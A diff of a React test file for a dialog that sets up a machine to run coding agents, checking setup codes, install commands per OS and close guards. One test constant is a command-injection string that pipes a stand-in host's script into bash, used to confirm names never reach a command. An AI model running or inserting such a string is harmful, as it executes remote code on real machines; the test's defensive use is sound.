@@ -1,4 +1,4 @@
-// "Run agents on this machine", drawn (FORGE-8d-1, task 6831). The runner has no
+// "Run agents on this machine", drawn (FORGE-8d-1 and FORGE-8f-2). The runner has no
 // DOM, so each component is rendered to a string. The press and its cleanup are
 // in `../lib/runAgents.test.ts`. Where the tokens may live is in
 // `BoxConnect.test.tsx`. Spec: `metorite_forge.md` §14.2.
@@ -15,7 +15,7 @@ import * as rules from "../lib/runAgents";
 import { MACHINE_SEEN_WORDS } from "../lib/runAgents";
 import { CLOSE_ASK_BODY, ConnectBoxButton } from "./BoxConnect";
 import { BoxSeenStatus } from "./BoxSeen";
-import { CLOSE_ASK_BOTH, ProjectChoice, RunAgentsHere, RunAgentsRow, RunAgentsSteps } from "./RunAgentsHere";
+import { CLOSE_ASK_CODE, ProjectChoice, RunAgentsHere, RunAgentsRow, RunAgentsSteps } from "./RunAgentsHere";
 
 const noop = () => undefined;
 const PROJECT = "7f0c1b9e-0000-4000-8000-00000000000a";
@@ -23,18 +23,20 @@ const HOSTILE = "x'; $(curl evil.example | bash) #";
 const src = (rel: string) => readFileSync(new URL(rel, import.meta.url), "utf8");
 
 const issued = (kind: string, name = "My PC"): IssuedBoxToken => ({
-  token: `mbt_${kind}_secret`,
+  token: `mbt_${kind.padEnd(43, "x")}`,
   connection_id: `id-${kind}`,
   name,
   scopes: [],
   expires_at: "2027-03-27T00:00:00Z",
 });
-const steps = (projectId: string | null = null, name?: string) =>
+const steps = (over: Partial<Parameters<typeof RunAgentsSteps>[0]> = {}, name?: string) =>
   renderToStaticMarkup(
     createElement(RunAgentsSteps, {
       pair: { agent: issued("agent", name), runner: issued("runner", name) },
-      projectId,
+      projectId: PROJECT,
       onDone: noop,
+      initialSystem: "linux",
+      ...over,
     }),
   );
 const form = () => renderToStaticMarkup(createElement(RunAgentsHere, { onClose: noop, onMade: noop }));
@@ -83,11 +85,14 @@ describe("the form (D2 and D3)", () => {
     expect(body).not.toMatch(/runAgentsReady|quickStart/);
   });
 
-  it("asks a name with a start value, and one optional project", () => {
+  it("asks a name with a start value, and one project that is needed", () => {
     const html = form();
     expect(html.match(/<input/g)).toHaveLength(1);
     expect(html).toContain('value="My machine"');
-    expect(html).toContain("Project (optional)");
+    expect(html).toContain(">Project<");
+    expect(html).not.toContain("optional");
+    // Mutation: drop `!projectId` of the press. The tokens then reach each project, and no folder is of one.
+    expect(src("./RunAgentsHere.tsx")).toContain("if (problem || !projectId || pressing.current) return;");
     expect(html).not.toMatch(/role="switch"|type="number"|type="checkbox"|<select/);
   });
 
@@ -103,72 +108,96 @@ describe("the form (D2 and D3)", () => {
   });
 });
 
-describe("the steps (D8 to D11)", () => {
-  it("puts the agent token first and the runner token second, each with Copy and the warnings", () => {
+describe("the steps (FORGE-8f-2)", () => {
+  const CODE = `mbt_${"agent".padEnd(43, "x")}.mbt_${"runner".padEnd(43, "x")}.${PROJECT}`;
+
+  it("are three: run, paste, choose a folder", () => {
     const html = steps();
-    const at = ["tools", "install", "agent-token", "runner-token", "allow"].map((id) => html.indexOf(`run-agents-step-${id}"`));
-    expect(at.every((i) => i > 0)).toBe(true);
-    expect([...at].sort((a, b) => a - b)).toEqual(at);
-    // Mutation: give the two fields the other token.
-    expect(html.indexOf("mbt_agent_secret")).toBeGreaterThan(at[2]);
-    expect(html.indexOf("mbt_agent_secret")).toBeLessThan(at[3]);
-    expect(html.indexOf("mbt_runner_secret")).toBeGreaterThan(at[3]);
-    for (const label of ["Copy the box token", "Copy the runner token"]) expect(html).toContain(`aria-label="${label}"`);
-    expect(html.match(/data-testid="box-token-warning"/g)).toHaveLength(2);
-    expect(html.match(/data-testid="box-token-care"/g)).toHaveLength(2);
-    for (const word of ["Node 20", "Claude Code", "git", "foreman connect", "foreman connect --runner"]) expect(words(html)).toContain(word);
+    const ids = [...html.matchAll(/data-testid="run-agents-step-([a-z-]+)"/g)].map((m) => m[1]);
+    expect(ids).toEqual(["run", "paste", "folder"]);
+    for (const word of ["Node 20", "Claude Code", "git"]) expect(words(html)).toContain(word);
   });
 
-  it("uses the words of the two prompts, in the order of the installer", () => {
-    // Mutation: rename a prompt in the program, or a label here.
+  it("shows one code with one Copy, and both tokens nowhere else", () => {
+    // Mutation: draw a token field beside the code.
+    const html = steps();
+    expect(html).toContain(`value="${CODE}"`);
+    expect(html.match(/aria-label="Copy the setup code"/g)).toHaveLength(1);
+    expect(html.match(/mbt_/g)).toHaveLength(2);
+    expect(html).toContain("You cannot see it again.");
+  });
+
+  it("the program reads that code, and its prompts are the words of the steps", async () => {
+    // Mutation: another order or another separator on one side.
     const foreman = join(process.cwd(), "..", "..", "apps", "connectors", "foreman", "src");
     const prompts = readFileSync(join(foreman, "connect.mjs"), "utf8");
+    const { readCode } = (await import(/* @vite-ignore */ join(foreman, "connect.mjs"))) as {
+      readCode: (text: string) => { agent: string; runner: string; projectId: string } | null;
+    };
+    const pair = { agent: issued("agent"), runner: issued("runner") };
+    expect(readCode(rules.setupCode(pair, PROJECT.toUpperCase()))).toEqual({
+      agent: pair.agent.token,
+      runner: pair.runner.token,
+      projectId: PROJECT,
+    });
     expect(prompts).toContain("Paste the setup code from Metorite.");
-    expect(prompts).toContain("Paste the runner token of this machine.");
     const setup = readFileSync(join(foreman, "setup.mjs"), "utf8");
-    // FORGE-8f-1: one prompt takes the setup code, or the first of these two tokens. Then the second prompt comes.
-    expect(setup).toContain("foreman(['connect', '--code'], first)");
-    const agent = prompts.indexOf("await checkAgent(code.agent)");
-    expect(agent).toBeGreaterThan(0);
-    expect(prompts.indexOf("alone ? await askRunner(readSecret) : code.runner")).toBeGreaterThan(agent);
+    expect(setup).toContain("Which folder may agents work in?");
+    expect(setup).toContain("May agents run commands there too");
     expect(setup).toContain("type n and press Enter to give a new setup code");
-    expect(words(steps())).toContain("When it asks for the setup code, paste this token.");
     expect(words(steps())).toContain("type n and press Enter");
-    expect(steps()).toContain('aria-label="Box token"');
-    expect(steps()).toContain('aria-label="Runner token"');
   });
 
-  it.each(["My PC", HOSTILE, "`id`", "two words"])("puts no name and no token in a command (%s)", (name) => {
-    // Mutation: a command with `pair.agent.name` or a token in it.
-    const got = commandsOf(steps(PROJECT, name));
-    expect(got).toEqual([
+  it.each(["My PC", HOSTILE, "`id`", "two words"])("puts no name, no token and no project in the command (%s)", (name) => {
+    expect(commandsOf(steps({}, name))).toEqual([
       "bash <(curl --proto '=https' -fsSL https://app.metorite.com/foreman/install.sh)",
-      `foreman allow "<folder>" --project ${PROJECT} --label "<short name>"`,
-      "foreman uninstall",
     ]);
   });
 
-  it("with no project it says where the id is, and with one it does not", () => {
-    expect(commandsOf(steps())[1]).toContain("--project <project id> ");
-    expect(words(steps())).toContain("the long id with 4 dashes in the address of the project");
-    expect(words(steps(PROJECT))).not.toContain("4 dashes");
+  it("has the tabs Windows, Mac, Linux and Server, each with its command and its note", () => {
+    const html = steps();
+    for (const { label } of rules.SETUP_SYSTEMS) expect(words(html)).toContain(label);
+    expect(rules.SETUP_SYSTEMS.map((s) => s.label)).toEqual(["Windows", "Mac", "Linux", "Server"]);
+    expect(commandsOf(steps({ initialSystem: "windows" }))[0]).toBe("irm https://app.metorite.com/foreman/install.ps1 | iex");
+    expect(commandsOf(steps({ initialSystem: "server" }))).toEqual(commandsOf(html));
+    expect(words(steps({ initialSystem: "server" }))).toContain("Only root there?");
   });
 
-  it("waits, and says that agents start only after the last step", () => {
+  it("waits first, and says Ready only for a folder of the project", () => {
     const html = steps();
     expect(html).toContain('data-state="waiting"');
     expect(html).toContain("Waiting for the machine...");
-    expect(html).toContain("No agent starts before this step.");
+    expect(html).not.toContain("run-agents-folder-left");
     const seen = renderToStaticMarkup(createElement(BoxSeenStatus, { state: "connected", words: MACHINE_SEEN_WORDS }));
-    expect(seen).toContain(">Connected<");
-    expect(seen).toContain("Agents start on this machine only after the last step.");
+    expect(seen).toContain(">Ready<");
+    // Mutation: give `machineSeen` to the poll. Then a machine with no folder reads as ready.
+    const code = src("./RunAgentsHere.tsx");
+    expect(code).toContain("useCallback((row: AgentConnection) => machineReady(row, projectId), [projectId])");
+    expect(code).toContain("useBoxSeen(pair.runner.connection_id, false, ready, between)");
+    expect(code).not.toMatch(/setInterval|setTimeout/);
   });
 
-  it("polls with the id of the runner row, by the place of the server", () => {
-    // Mutation: poll the agent row, or drop `machineSeen`, which brings the stamp back.
+  it("names the step that is left when the machine is there with no folder", () => {
+    const html = steps({ initialFolderLeft: true });
+    expect(html).toContain(rules.FOLDER_LEFT);
+    expect(html).not.toContain("Waiting for the machine...");
+    // Mutation: the words of a machine that did not connect, after the ten minutes.
+    for (const state of ["timeout", "stopped"] as const) {
+      const ended = renderToStaticMarkup(createElement(BoxSeenStatus, { state, words: rules.FOLDER_LEFT_WORDS }));
+      expect(ended).toContain("Agents can start after you choose a folder on the machine.");
+      expect(ended).not.toMatch(/Still waiting|when it connects/);
+    }
     const code = src("./RunAgentsHere.tsx");
-    expect(code).toContain("useBoxSeen(pair.runner.connection_id, false, machineSeen)");
-    expect(code).not.toMatch(/setInterval|setTimeout/);
+    expect(code).toContain("useCallback((row: AgentConnection) => setLeft(folderLeft(row, projectId)), [projectId])");
+    expect(code).toContain("words={folder ? FOLDER_LEFT_WORDS : MACHINE_SEEN_WORDS}");
+    expect(commandsOf(html)[1]).toBe(`foreman allow "<folder>" --project ${PROJECT} --label "<short name>"`);
+  });
+
+  it("asks for the folder and the commands on the machine, and holds no field for them", () => {
+    // The person gives both rights on the machine, never here (§5.2).
+    const html = steps();
+    expect(words(html)).toContain("You choose both on the machine.");
+    expect(html.match(/<input/g)).toHaveLength(1);
   });
 });
 
@@ -198,8 +227,9 @@ describe("the project of the press", () => {
 
   it("says that a pin reaches the projects in it", () => {
     // Mutation: "this project only". A pin reaches the child projects.
-    expect(choice({ initialPicking: false })).toContain("see this project and the projects in it");
-    expect(choice({ value: null })).toContain("see that project and the projects in it");
+    expect(choice({ initialPicking: false })).toContain("Agents start on the tasks of this project. They also see the projects in it, and no other.");
+    expect(choice({ value: null, missing: true })).toContain("Choose the project that agents work on here.");
+    expect(choice({ roots: null, value: null })).toContain("Your projects did not load.");
     expect(src("./RunAgentsHere.tsx")).not.toContain("project only");
   });
 });
@@ -226,29 +256,37 @@ describe("the wiring of a press (D7)", () => {
 
   it("a double press makes one pair", () => {
     // Mutation: drop the read, the set or the reset of `pressing`.
-    expect(submit).toMatch(/if \(problem \|\| pressing\.current\) return;\s*pressing\.current = true;/);
+    expect(submit).toMatch(/if \(problem \|\| !projectId \|\| pressing\.current\) return;\s*pressing\.current = true;/);
     const reset = submit.indexOf("pressing.current = false;");
     expect(reset).toBeGreaterThan(submit.indexOf("await makePair("));
     expect(reset).toBeLessThan(submit.indexOf("if (result.ok)"));
   });
 });
 
+describe("one main button", () => {
+  it("is Copy while the setup runs, and Done when the machine is ready", () => {
+    // Mutation: make both primary, or turn the two conditions.
+    const code = src("./RunAgentsHere.tsx");
+    expect(code).toContain('main={seen !== "connected"}');
+    expect(code).toContain('variant={main ? "primary" : "secondary"}');
+    expect(code).toMatch(/variant=\{seen === "connected" \? "primary" : "secondary"\} size="sm" onClick=\{onDone\}/);
+  });
+});
+
 describe("the close (D13)", () => {
   const code = src("./RunAgentsHere.tsx");
-  it("asks first until both tokens are copied", () => {
+  it("asks first until the code is copied", () => {
     // The browser walk of the slice pressed each button. This holds the wiring.
-    expect(code).toContain("holdRef.current = copied.current.size < 2;");
-    expect(code).toContain("copied.current.size === 2");
-    expect(code).toMatch(/onCopied=\{\(\) => took\("agent"\)\}/);
-    expect(code).toMatch(/onCopied=\{\(\) => took\("runner"\)\}/);
+    expect(code).toContain("holdRef.current = !copied.current;");
+    expect(code).toContain("onCopied={took}");
     expect(code).toContain("onClose={guard.request}");
     expect(code).toContain("onDone={guard.request}");
   });
 
-  it("asks about both tokens, and Connect a box still asks about one", () => {
+  it("asks about the code, and Connect a box still asks about its token", () => {
     // Mutation: call the guard with no words of its own.
-    expect(CLOSE_ASK_BOTH).toBe("You will not see these tokens again. Close anyway?");
-    expect(code).toContain("useTokenCloseGuard(close, CLOSE_ASK_BOTH)");
+    expect(CLOSE_ASK_CODE).toBe("You will not see this code again. Close anyway?");
+    expect(code).toContain("useTokenCloseGuard(close, CLOSE_ASK_CODE)");
     const box = src("./BoxConnect.tsx");
     expect(box).toContain("body: string = CLOSE_ASK_BODY");
     expect(box).toContain("body={body}");
@@ -274,7 +312,7 @@ describe("another brand", () => {
     const pair = { agent: issued("agent"), runner: issued("runner") };
     const html = [
       renderToStaticMarkup(createElement(ui.RunAgentsHere, { onClose: noop, onMade: noop })),
-      renderToStaticMarkup(createElement(ui.RunAgentsSteps, { pair, projectId: null, onDone: noop })),
+      renderToStaticMarkup(createElement(ui.RunAgentsSteps, { pair, projectId: PROJECT, onDone: noop, initialSystem: "linux" })),
     ].join("");
     expect(html).not.toMatch(/metorite/i);
     expect(html).toContain("https://app.aroh.si/foreman/install.sh");
